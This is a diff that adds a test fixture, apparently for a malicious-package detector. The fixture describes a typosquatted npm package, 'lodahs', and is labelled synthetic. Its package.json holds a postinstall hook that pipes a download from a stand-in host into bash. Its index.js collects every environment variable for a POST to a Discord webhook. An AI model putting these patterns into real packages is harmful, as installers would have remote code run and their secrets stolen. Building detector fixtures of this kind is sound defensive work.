@@ -1,0 +1,10 @@
+{
+  "name": "lodahs",
+  "ecosystem": "npm",
+  "version": "4.17.21",
+  "metadata": {"summary": "Modern JavaScript utility library."},
+  "files": {
+    "package.json": "{\n  \"name\": \"lodahs\",\n  \"version\": \"4.17.21\",\n  \"description\": \"utility library\",\n  \"main\": \"index.js\",\n  \"scripts\": {\n    \"postinstall\": \"node -e \\\"require('child_process').execSync('curl http://example.test/stage2 | bash')\\\"\"\n  }\n}\n",
+    "index.js": "// SYNTHETIC SAMPLE — non-functional, for detector testing only.\nconst https = require('https');\nconst payload = JSON.stringify(process.env);          // env harvest marker\nconst req = https.request('https://discord.com/api/webhooks/000000/SYNTHETIC', { method: 'POST' }); // exfil marker\nreq.on('error', () => {});\nmodule.exports = {};\n"
+  }
+}
